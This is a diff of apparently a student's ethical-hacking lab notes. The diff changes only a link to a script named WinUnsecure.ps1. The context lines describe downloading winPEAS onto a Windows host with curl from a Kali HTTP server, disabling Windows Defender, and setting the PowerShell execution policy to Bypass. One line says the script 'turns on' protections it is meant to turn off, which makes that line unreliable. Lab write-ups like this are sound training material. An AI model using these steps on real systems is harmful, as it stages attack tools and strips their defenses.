@@ -20,7 +20,7 @@ Using Kali as a hotspot to pickup any files is a smart idea, running python3 -m 
 
 Then in cmd ran "curl http://10.0.17.36:8000/winPEAS.bat -o winPEAS.bat" it saved the .bat in the current dirrectory which was C:\Users\champuser
 
-I ran into a issue where Windows Defender would just delete winPEAS, my solution was to turn it off, I create a very basic .ps1 script called [WinUnsecure.ps1](EthHack\WinUnsecure) this turns on real time monitoring and domain, private, and public firewall.
+I ran into a issue where Windows Defender would just delete winPEAS, my solution was to turn it off, I create a very basic .ps1 script called [WinUnsecure.ps1](https://github.com/jacob-greeley/EthHack/blob/main/WinUnsecure.ps1) this turns on real time monitoring and domain, private, and public firewall.
 
 Ran "Set-ExecutionPolicy -Scope CurrentUser -ExecutionPolicy Bypass" and type Y
 
